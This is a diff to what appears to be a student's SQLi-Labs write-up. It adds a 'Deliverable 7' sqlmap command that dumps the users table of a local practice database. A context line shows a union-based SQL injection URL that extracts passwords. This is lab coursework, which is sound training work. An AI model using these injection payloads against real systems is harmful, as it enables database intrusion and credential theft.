@@ -13,6 +13,12 @@
 http://127.0.0.1:8090/Less-1?id=-1%27%20union%20all%20select%201,2,GROUP_CONCAT(password)%20FROM%20users%20--+
 ![{44B33B3A-F1E2-4B88-8DDD-F66D9B406459}](https://github.com/user-attachments/assets/a5294296-f36d-478d-81df-37966ad2c25e)
 
+**Deliverable 7**
+```
+# -D specifies database, --dump outputs to terminal, -T specifies the table.
+sqlmap http://127.0.0.1:8090/Less-1?id=1 -D security --dump -T users
+```
+![{B91A1E83-AE13-4AB4-8C27-7C62BAA77A27}](https://github.com/user-attachments/assets/16239ce6-7075-4bbd-b14d-747b96ed352e)
 
 
 
